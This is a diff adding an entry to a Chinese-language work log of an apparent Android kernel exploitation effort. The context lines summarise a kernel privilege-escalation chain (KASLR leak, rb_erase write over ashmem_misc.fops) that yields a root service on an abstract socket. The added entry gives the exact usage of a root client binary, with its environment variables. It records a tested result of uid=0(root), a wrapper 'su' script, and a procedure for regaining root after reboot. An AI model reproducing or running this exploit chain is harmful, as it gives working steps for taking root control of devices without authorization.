@@ -12534,3 +12534,12 @@ echo "=== KP 尾 4 ==="; grep -a "^KP " tmp/root/credhack_attempts.log|tail -4|s
   · /proc/net/unix: `… @smg986u1.g49`（抽象 socket listener 在）
 - ✓ 目标完成：KASLR 泄漏 → page holder → hybrid rb_erase 写 ashmem_misc.fops →
   catcher taskwork route → uid-0 service（@smg986u1.g49）。
+
+### A767（2026-01-01 ~19:55）root 客户端：a55_root_client + a55su 包装脚本
+- 推 /tmp/HYJ/artifacts/attempt68/a55_root_client → /data/local/tmp/gl/a55_root_client（bionic, 30568B）。
+- 用法：env IONSTACK_A55_ABSTRACT_NAME=smg986u1.g49 IONSTACK_A55_AUTH_NONCE=<64个0>
+  IONSTACK_A55_AUTH_UID=2000 IONSTACK_A55_EXPECT_SERVICE_PID=<service pid> ./a55_root_client -c <cmd>
+  实测 `-c id` → uid=0(root) gid=0(root) ... context=u:r:shell:s0
+- 写了包装脚本 /data/local/tmp/gl/a55su：自动从 ps 找 uid0 的 sh（service pid），套 env 调 client -c；
+  实测 `a55su id` 同样 uid=0。
+- 注：临时 root，重启即失效；重启后先跑 /tmp/a59_loop.sh 重新拿服务，再用 a55su。
